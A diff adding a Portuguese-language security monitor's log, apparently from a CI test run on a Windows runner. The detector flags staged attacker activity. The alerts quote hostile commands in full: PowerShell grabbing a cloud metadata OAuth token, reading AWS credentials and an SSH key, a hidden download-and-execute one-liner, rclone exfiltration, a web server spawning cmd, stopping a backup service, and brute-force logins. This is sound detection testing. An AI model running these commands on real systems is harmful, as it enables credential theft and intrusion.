@@ -1,0 +1,48 @@
+﻿[24/12 16:55:38] Motor iniciado. Verificação rápida a cada 5 min, completa a cada 15 min.
+[24/12 16:55:38] Iniciando verificação rápida...
+[24/12 16:55:49] [Alerta] Novo serviço instalado: Serviço 'Microsoft Azure Network Adapter Virtual Bus': \SystemRoot\System32\drivers\mana_bus.sys
+[24/12 16:55:49] [Alerta] Novo serviço instalado: Serviço 'Microsoft Azure Network Adapter': \SystemRoot\System32\drivers\mana.sys
+[24/12 16:55:49] [Alerta] Novo serviço instalado: Serviço 'KslD': system32\drivers\wd\KslD.sys
+[24/12 16:55:49] [Alerta] Conta criada: Conta 'testemd' criada por 'runneradmin'.
+[24/12 16:55:49] [Alerta] Novo serviço instalado: Serviço 'Cobian Backup de teste': C:\md\svc.exe
+[24/12 16:55:50] Painel atualizado (23 KB).
+[24/12 16:55:50] Verificação concluída em 12s. Pontuação 50 | críticos 1 | alertas 20
+[24/12 16:55:50] Iniciando verificação completa...
+[24/12 16:55:50] Consultando o Windows Update (pode demorar alguns minutos)...
+[24/12 16:56:22] [Alerta] Proteção: mineração: Possível mineração de criptomoeda: provjobd.exe567507560 (PID 3520) em C:\Users\RUNNER~1\AppData\Local\Temp\provjobd.exe567507560 - o arquivo tem marcas de minerador (xmrig, randomx, ethash); confira. Só alerta.
+[24/12 16:56:22] Painel atualizado (26 KB).
+[24/12 16:56:22] Verificação concluída em 32s. Pontuação 50 | críticos 1 | alertas 20
+[24/12 17:00:50] Iniciando verificação rápida...
+[24/12 17:00:53] [Alerta] Regra 32: Programa estranho lendo as credenciais da máquina: O programa powershell.EXE falou com o serviço de metadados da cloud, que entrega as credenciais desta máquina. Comando: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.EXE" -command ". 'D:\a\_temp\a4dcd3f9-8a41-48fd-aa00-3ab3ce993b05.ps1'"
+[24/12 17:00:53] [Critico] Regra 32: Programa estranho lendo as credenciais da máquina: O programa estranho.exe falou com o serviço de metadados da cloud, que entrega as credenciais desta máquina. Comando: "C:\Users\Public\md\estranho.exe" liga 169.254.169.254 80 25  O programa foi pausado; para liberar, use Desfazer na aba Correções.
+[24/12 17:00:53] [Alerta] Regra 33: Leitura de chaves de cloud e SSH: O programa peca.exe abriu um arquivo de chaves de acesso (cloud ou SSH) (usuário runnervm4wwbs\runneradmin). Arquivo: C:\Users\runneradmin\.ssh\id_rsa. Programa: C:\md\peca.exe Regra em Observar: nada foi bloqueado.
+[24/12 17:00:53] [Alerta] Regra 33: Leitura de chaves de cloud e SSH: O cmd.exe leu um arquivo de chaves de acesso (cloud ou SSH) (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\system32\cmd.exe" /c "type %USERPROFILE%\.aws\credentials" Regra em Observar: nada foi bloqueado.
+[24/12 17:00:53] [Critico] Regra 32: Programa estranho lendo as credenciais da máquina: Leitura das credenciais da máquina no serviço de metadados da cloud pelo powershell.exe (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -WindowStyle Hidden -Command "Start-Sleep 12; Invoke-RestMethod http://169.254.169.254/metadata/identity/oauth2/token *** @{Metadata='true'}"  O programa foi pausado; para liberar, use Desfazer na aba Correções.
+[24/12 17:00:53] [Alerta] Nova porta aberta: TCP 8800 em :: (System)
+[24/12 17:00:53] [Alerta] Nova porta aberta: TCP 8443 em :: (System)
+[24/12 17:00:53] [Alerta] Regra 34: Agente de cloud ou de backup parado: Comando para parar um agente de cloud ou de backup (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\system32\sc.exe" stop CobianTeste Regra em Observar: nada foi bloqueado.
+[24/12 17:00:53] Painel atualizado (31 KB).
+[24/12 17:00:53] Verificação concluída em 3s. Pontuação 50 | críticos 1 | alertas 20
+[24/12 17:05:51] Iniciando verificação rápida...
+[24/12 17:05:53] [Alerta] Regra 36: Servidor web ou SQL abrindo o prompt: O servidor w3wp abriu o cmd.exe (usuário runnervm4wwbs\runneradmin). Comando: "cmd.exe" /c echo normal
+[24/12 17:05:53] [Critico] Regra 36: Servidor web ou SQL abrindo o prompt: O servidor w3wp abriu o cmd.exe (usuário runnervm4wwbs\runneradmin). Comando: "cmd.exe" /c whoami & ping -n 15 127.0.0.1 O programa foi pausado; para liberar, use Desfazer na aba Correções.
+[24/12 17:05:53] [Critico] Regra 37: PowerShell escondido que baixa e executa: O powershell.exe baixou e executou um programa da internet, escondido (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -w hidden -Command "Start-Sleep 12; iex (New-Object Net.WebClient).DownloadString('http://127.0.0.1:9/a.ps1')"  O programa foi pausado; para liberar, use Desfazer na aba Correções.
+[24/12 17:05:53] [Alerta] Regra 39: Envio grande de dados para fora: Programa de envio de arquivos para fora: rclone.exe (usuário runnervm4wwbs\runneradmin). Comando: "C:\md\rclone.exe" dorme 15 copy C:\md remoto:pasta --transfers 4  Regra em Observar: nada foi bloqueado.
+[24/12 17:05:53] [Alerta] Regra 35: Porta de administração aberta para a internet: A porta 445 (compartilhamento de arquivos (SMB)) recebeu conexão direto da internet, de 1 endereço. Exemplos: 203.0.113.201. Libere essa porta só para a VPN ou para os IPs da equipe, nas regras de rede da cloud (Security List ou grupo de segurança). Regra em Observar: nada foi bloqueado.
+[24/12 17:05:53] [Alerta] Regra 39: Envio grande de dados para fora: O programa estranho.exe enviou 0,0 GB para a internet em até 1 hora. Enviou para 203.0.113.200. Programa: C:\Users\Public\md\estranho.exe (PID 3324). Se for backup ou cópia combinada, é normal. Regra em Observar: nada foi bloqueado.
+[24/12 17:05:53] [Alerta] Regra 35: Porta de administração aberta para a internet: A porta 3389 (Área de Trabalho Remota) recebeu conexão direto da internet, de 1 endereço. Exemplos: 203.0.113.201. Libere essa porta só para a VPN ou para os IPs da equipe, nas regras de rede da cloud (Security List ou grupo de segurança). Regra em Observar: nada foi bloqueado.
+[24/12 17:05:53] [Alerta] Proteção: mineração: Possível mineração de criptomoeda: estranho.exe (PID 3324) em C:\Users\Public\md\estranho.exe - conexão a porta usada por pools de mineração (203.0.113.200:7777); confira o programa. Só alerta.
+[24/12 17:05:53] [Critico] Regra 3: Insistência em conta nunca usada neste servidor: A máquina 10.99.0.2 foi bloqueada por 1 hora: errou a senha 10 vezes em 10 minutos na conta 'testemd', com que essa máquina nunca entrou aqui. Para liberar: aba Proteção, botão Desbloquear.
+[24/12 17:05:53] [Critico] Regra 38: Login certo depois de várias senhas erradas: A máquina 10.99.0.2 entrou com a conta 'testemd' depois de 12 senhas erradas em sequência rápida, no ritmo de um programa. A conta 'testemd' pode estar comprometida: troque a senha dela e confira o que foi feito. Ela já tinha sido bloqueada.
+[24/12 17:05:53] [Alerta] Proteção: IP bloqueado (força bruta): IP 203.0.113.200 bloqueado: 2 falhas de login em 3 s via Logon do Windows (4625) (usuários: testemd) - detectado em tempo real
+[24/12 17:05:53] [Critico] Regra 38: Login certo depois de várias senhas erradas: O IP 203.0.113.200 entrou com a conta 'testemd' depois de 12 senhas erradas em sequência rápida, no ritmo de um programa. A conta 'testemd' pode estar comprometida: troque a senha dela e confira o que foi feito. O IP já estava bloqueado.
+[24/12 17:05:53] [Alerta] Regra 34: Agente de cloud ou de backup parado: O agente de cloud ou backup parou: serviço 'Cobian Backup de teste'. Estava rodando e está parado há 5 minutos. Regra em Observar: nada foi bloqueado.
+[24/12 17:05:53] [Alerta] Possível força bruta: 12 senha(s) errada(s) na última hora e 12 nas últimas 24 h para 'testemd' vindas de 10.99.0.2.
+[24/12 17:05:53] [Alerta] Possível força bruta: 12 senha(s) errada(s) na última hora e 12 nas últimas 24 h para 'testemd' vindas de 203.0.113.200.
+[24/12 17:05:54] Painel atualizado (41 KB).
+[24/12 17:05:54] Verificação concluída em 2s. Pontuação 50 | críticos 1 | alertas 21
+[24/12 17:10:51] Iniciando verificação completa...
+[24/12 17:10:52] Consultando o Windows Update (pode demorar alguns minutos)...
+[24/12 17:10:58] [Alerta] Regra 42: Máquina que parou de responder à Central: 3 máquinas pararam de responder à Central há mais de 3 minutos: SRV-A, SRV-B e SRV-OUTRA. Confira se foram desligadas ou se estão sem rede. Regra em Observar: nada foi bloqueado.
+[24/12 17:10:58] Painel atualizado (42 KB).
+[24/12 17:10:58] Verificação concluída em 7s. Pontuação 50 | críticos 1 | alertas 21
